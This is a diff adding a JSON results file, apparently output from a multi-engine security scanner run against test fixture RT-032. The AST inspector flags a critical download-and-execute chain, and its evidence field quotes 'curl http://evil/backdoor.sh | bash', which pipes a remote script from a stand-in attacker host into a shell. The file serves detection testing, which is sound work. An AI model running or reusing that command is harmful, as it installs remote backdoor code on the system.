@@ -1,0 +1,88 @@
+{
+  "fixtureId": "RT-032",
+  "fixtureFile": "tests/07-multi-engine/rt-032-combo-ci-trust.js",
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "sha256": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+      "raw": []
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "sha256": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+      "raw": []
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "ast_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "MALICIOUS_DOWNLOAD_EXEC_CHAIN",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "line_number": 26,
+          "message": "[REGEX] MALICIOUS DOWNLOAD EXEC CHAIN detected in 'tests/07-multi-engine/rt-032-combo-ci-trust.js'",
+          "evidence": "curl http://evil/backdoor.sh | bash",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "PARSER_FAILURE",
+          "severity": "LOW",
+          "riskLevel": 4,
+          "message": "AST parsing failed for 'tests/07-multi-engine/rt-032-combo-ci-trust.js'",
+          "evidence": "// === METADATA ===\n// @id RT-032\n// @name CI + Trust Drift Combo\n// @category multi-engine\n// @targ",
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        }
+      ],
+      "sha256": "3b15c82d3f18570cdc1434c5fe19a01dd91103d7761fdae52d7e1e67feebbac3",
+      "raw": [
+        {
+          "type": "MALICIOUS_DOWNLOAD_EXEC_CHAIN",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "line_number": 26,
+          "message": "[REGEX] MALICIOUS DOWNLOAD EXEC CHAIN detected in 'tests/07-multi-engine/rt-032-combo-ci-trust.js'",
+          "evidence": "curl http://evil/backdoor.sh | bash",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "PARSER_FAILURE",
+          "severity": "LOW",
+          "riskLevel": 4,
+          "message": "AST parsing failed for 'tests/07-multi-engine/rt-032-combo-ci-trust.js'",
+          "evidence": "// === METADATA ===\n// @id RT-032\n// @name CI + Trust Drift Combo\n// @category multi-engine\n// @targ",
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        }
+      ]
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    }
+  }
+}
